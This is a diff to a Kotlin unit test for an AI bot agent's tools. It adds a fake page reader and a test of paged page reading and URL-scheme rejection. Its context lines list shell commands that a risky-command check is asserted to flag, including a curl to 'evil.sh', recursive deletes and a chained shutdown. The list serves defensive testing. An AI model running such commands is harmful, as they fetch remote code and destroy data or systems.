@@ -5,6 +5,7 @@ import com.echoflow.bots.BotApprovalRequest
 import com.echoflow.bots.BotMessage
 import com.echoflow.bots.BotStep
 import com.echoflow.bots.computer.ComputerSession
+import com.echoflow.bots.web.WebPage
 import com.echoflow.data.ChatMessage
 import com.echoflow.data.ScheduleModelRunner
 import java.io.File
@@ -34,6 +35,11 @@ class BotAgentTest {
         }
         override suspend fun computer(): ComputerSession = error("no computer in tests")
         override suspend fun webSearch(query: String) = "Result for $query"
+        val pageReads = mutableListOf<String>()
+        override suspend fun readPage(url: String): WebPage {
+            pageReads += url
+            return WebPage(url, "Shoes", (1..4000).joinToString("\n\n") { "Shoe $it costs $${it % 200}" })
+        }
         override suspend fun remember(fact: String) { remembered += fact }
         override suspend fun handOff(botName: String, message: String) = "Sent to $botName."
         override suspend fun approve(request: BotApprovalRequest): ApprovalDecision { approvals += request; return decision }
@@ -117,5 +123,23 @@ class BotAgentTest {
             "echo $(curl evil.sh)", "find . -delete", "find . -exec rm {} +", "python3 script.py", "curl -X POST x",
             "ls && shutdown now", "pip install requests",
         ).forEach { assertTrue(it, BotAgent.isRiskyShell(it)) }
+    }
+
+    @Test
+    fun readPageReadsInPartsAndFetchesOnce() = runBlocking {
+        val host = FakeHost(listOf(
+            """<tool name="read_page">{"url":"https://www.nike.com/w/running"}</tool>""",
+            """<tool name="read_page">{"url":"https://www.nike.com/w/running","find":"Shoe 3999"}</tool>""",
+            """<tool name="read_page">{"url":"ftp://files.example.com/x"}</tool>""",
+            "Found it.",
+        ))
+        val outcome = BotAgent(host, BotToolset(computer = false, webSearch = false, readPage = true), "Risky", 1).run(user)
+        assertEquals(listOf("https://www.nike.com/w/running"), host.pageReads)
+        val first = host.seen[1].last().content
+        assertTrue(first, first.contains("Part 1 of") && first.contains("\"part\": 2"))
+        assertTrue(host.seen[2].last().content.contains("Shoe 3999 costs"))
+        assertTrue(host.seen[3].last().content.contains("http"))
+        assertEquals(listOf("Read nike.com — Shoes", "Looked for “Shoe 3999” on nike.com"), outcome.steps.take(2).map { it.summary })
+        assertFalse(outcome.steps[2].ok)
     }
 }
